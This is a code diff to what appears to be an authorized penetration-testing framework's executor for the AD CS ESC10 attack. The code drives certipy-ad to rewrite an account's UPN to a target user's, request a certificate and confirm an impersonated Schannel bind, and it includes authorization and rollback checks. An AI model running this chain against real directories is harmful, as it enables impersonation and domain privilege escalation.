@@ -11,6 +11,7 @@ is not assumed: a successful mapped Schannel bind is the terminal proof.
 from __future__ import annotations
 
 import re
+from contextlib import contextmanager
 from pathlib import Path
 
 from .. import proof, states
@@ -94,9 +95,14 @@ class ADCSESC10Executor(ADCSESC1Executor):
         auth[1] = f"{self._sam(cfg.username)}@{cfg.domain}"
         return auth
 
-    def _account_read(self, ctx, sam, steps=None):
+    @contextmanager
+    def _identity_binding(self, ctx, v):
+        auth = self._victim_auth(ctx.config)
+        yield self._sam(ctx.config.username), auth, auth, None
+
+    def _account_read(self, ctx, sam, steps=None, auth=None):
         cfg = ctx.config
-        argv = ["certipy-ad", "account", "read", *self._victim_auth(cfg),
+        argv = ["certipy-ad", "account", "read", *(auth or self._victim_auth(cfg)),
                 "-dc-ip", cfg.dc_ip, "-user", sam]
         res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s)
         output = (res.stdout or "") + (res.stderr or "")
@@ -108,9 +114,9 @@ class ADCSESC10Executor(ADCSESC1Executor):
                                          else "account read unconfirmed"))
         return read_ok, (match.group(1) if match else None)
 
-    def _account_update(self, ctx, sam, upn, steps=None):
+    def _account_update(self, ctx, sam, upn, steps=None, auth=None):
         cfg = ctx.config
-        argv = ["certipy-ad", "account", "update", *self._victim_auth(cfg),
+        argv = ["certipy-ad", "account", "update", *(auth or self._victim_auth(cfg)),
                 "-dc-ip", cfg.dc_ip, "-user", sam, "-upn", upn or ""]
         res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s)
         ok = res.returncode == 0 and bool(_UPDATED.search(
@@ -123,16 +129,24 @@ class ADCSESC10Executor(ADCSESC1Executor):
         if ctx.authorizer.authorize("rollback", {"account": obligation["account"]}) == "denied":
             return False
         updated = self._account_update(ctx, obligation["account"],
-                                       obligation["original_upn"], steps)
-        read_ok, observed = self._account_read(ctx, obligation["account"], steps)
+                                       obligation["original_upn"], steps,
+                                       obligation.get("writer_auth"))
+        read_ok, observed = self._account_read(ctx, obligation["account"], steps,
+                                               obligation.get("writer_auth"))
         original = obligation["original_upn"]
-        return updated and read_ok and (observed.casefold() == original.casefold()
+        return updated and read_ok and (observed is not None
+                                       and observed.casefold() == original.casefold()
                                        if original is not None else observed is None)
 
     def execute(self, ctx, finding, params):
+        v = values(params)
+        with self._identity_binding(ctx, v) as binding:
+            return self._execute_bound(ctx, finding, params, binding)
+
+    def _execute_bound(self, ctx, finding, params, binding):
         cfg, v = ctx.config, values(params)
         artifact = {}
-        sam = self._sam(cfg.username)
+        sam, writer_auth, enroller_auth, enroller_env = binding
         target_upn = self._upn(v["impersonate"], cfg.domain)
         out_dir = Path(ctx.output_dir)
         out_dir.mkdir(parents=True, exist_ok=True)
@@ -149,7 +163,7 @@ class ADCSESC10Executor(ADCSESC1Executor):
             errors.append("retention_unsupported_in_composed_chain")
             return finish()
 
-        read_ok, original = self._account_read(ctx, sam, steps)
+        read_ok, original = self._account_read(ctx, sam, steps, writer_auth)
         if not read_ok or (original is not None and original.casefold() == target_upn.casefold()):
             errors.append("original_upn_unconfirmed_or_already_target")
             return finish()
@@ -165,12 +179,13 @@ class ADCSESC10Executor(ADCSESC1Executor):
         ctx._pending_teardown = {
             **key_material_obligation(out_dir, ca=v["ca"], serial=None),
             "account": sam, "original_upn": original, "request_started": False,
+            "writer_auth": writer_auth,
         }
-        if not self._account_update(ctx, sam, target_upn, steps):
+        if not self._account_update(ctx, sam, target_upn, steps, writer_auth):
             errors.append("upn_update_failed")
             # A failed write can still have applied. Read back before deciding
             # whether teardown is required; an unchanged original is clean.
-            read_ok, observed = self._account_read(ctx, sam, steps)
+            read_ok, observed = self._account_read(ctx, sam, steps, writer_auth)
             unchanged = read_ok and (observed.casefold() == original.casefold()
                                      if original is not None and observed is not None
                                      else original is None and observed is None)
@@ -180,7 +195,7 @@ class ADCSESC10Executor(ADCSESC1Executor):
                 mutation["applied"] = True
             return finish()
         mutation["applied"] = True
-        read_ok, observed = self._account_read(ctx, sam, steps)
+        read_ok, observed = self._account_read(ctx, sam, steps, writer_auth)
         if not read_ok or observed is None or observed.casefold() != target_upn.casefold():
             errors.append("upn_write_not_confirmed")
             return finish()
@@ -195,10 +210,11 @@ class ADCSESC10Executor(ADCSESC1Executor):
         if verdict == "approved":
             gate.update(classifier="approved", op="adcs_cert_request")
 
-        argv = ["certipy-ad", "req", *self._victim_auth(cfg), "-dc-ip", cfg.dc_ip,
+        argv = ["certipy-ad", "req", *enroller_auth, "-dc-ip", cfg.dc_ip,
                 "-target", v["ca_host"], "-ca", v["ca"], "-template", v["template"]]
         ctx._pending_teardown["request_started"] = True
-        res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
+        res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir),
+                             env=enroller_env)
         output = (res.stdout or "") + (res.stderr or "")
         cert_upn = _CERT_UPN.search(output)
         issued = (res.returncode == 0 and bool(_RE_REQ_ISSUED.search(output))
@@ -225,9 +241,15 @@ class ADCSESC10Executor(ADCSESC1Executor):
         san = _SAN_UPN.search(output)
         mapped = _SCHANNEL_ID.search(output)
         target_sam = self._sam(v["impersonate"])
-        mapped_sam = mapped.group(1).rsplit("\\", 1)[-1] if mapped else ""
+        # Certipy can render one or several literal backslashes between the
+        # NetBIOS domain and SAM name. Treat only that separator run as syntax.
+        mapped_parts = re.split(r"\\+", mapped.group(1)) if mapped else []
+        mapped_domain, mapped_sam = (mapped_parts if len(mapped_parts) == 2
+                                     else ("", ""))
         auth_ok = (res.returncode == 0 and san is not None and mapped is not None
                    and san.group(1).casefold() == target_upn.casefold()
+                   and mapped_domain.casefold() in
+                   {cfg.domain.casefold(), cfg.netbios.casefold()}
                    and mapped_sam.casefold() == target_sam.casefold())
         steps.append(StepRecord("schannel_auth", auth_ok, redact_argv(argv), res.returncode))
         if not auth_ok:
